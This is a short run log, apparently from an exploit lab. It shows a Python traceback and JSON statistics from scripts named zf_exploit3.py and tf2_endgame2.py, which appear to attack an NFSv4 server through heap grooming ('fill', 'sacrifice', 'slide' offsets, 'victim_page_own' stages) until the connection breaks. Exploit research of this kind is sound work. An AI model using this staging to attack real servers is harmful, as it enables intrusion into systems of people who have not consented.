+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 1924, in main
+    rc = run_endgame(ch, None)
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 1522, in run_endgame
+    sid = build_victim(ch, args, index=k)
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 602, in build_victim
+    found = ch.p1_victim(index)
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 1212, in p1_victim
+    ok = self.prime_victim(sid, min(n, self.p.prime_count), self.ident)
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 2497, in prime_victim
+    if self.cn.sequence(sid, 1, 0, i,
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 302, in sequence
+    return orig(sid, seqid, cachethis, slot, tag=tag,
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 1738, in sequence
+    st, body, full = self.call([op_sequence(sid, seqid, cachethis, slot)],
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 1710, in call
+    return self.t.call(compound(tag, ops), cred=cred, label=label)
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 1658, in call
+    self.s.sendall(p32(0x80000000 | len(msg)) + msg)     # last-fragment bit
+BrokenPipeError: [Errno 32] Broken pipe
+  39.61s [J] {"boot": "i32", "error": "BrokenPipeError(32, 'Broken pipe')", "kind": "abort", "mode": "endgame", "t": 39.609}
+  39.61s [J] {"arms": 15, "boot": "i32", "kind": "done", "march_budget": 256, "marks": 126, "mode": "endgame", "probes": 5166, "rc": 1, "rpc": {"arm1": 15, "arm2": 15, "bind_conn": 256, "create_session": 1, "create_victim": 4, "disarm": 123, "exchange_id": 1, "export_fh": 1, "fill": 512, "fillprobe": 756, "guard": 4, "lookup_fh": 1, "map0": 3, "map_disarm": 3, "mark": 126, "prime": 127, "probe": 5166, "reclaim_complete": 1, "reprime": 123, "sacrifice": 4, "sacrifice_destroy": 4, "slide0x6c0": 3, "slide0xde0": 3, "slide0xf00": 3, "slide0xf60": 3}, "stages": [{"ok": true, "stage": "victim_page_own"}, {"ok": true, "stage": "victim_page_own"}, {"ok": true, "stage": "victim_page_own"}], "strict_march": true, "t": 39.609}
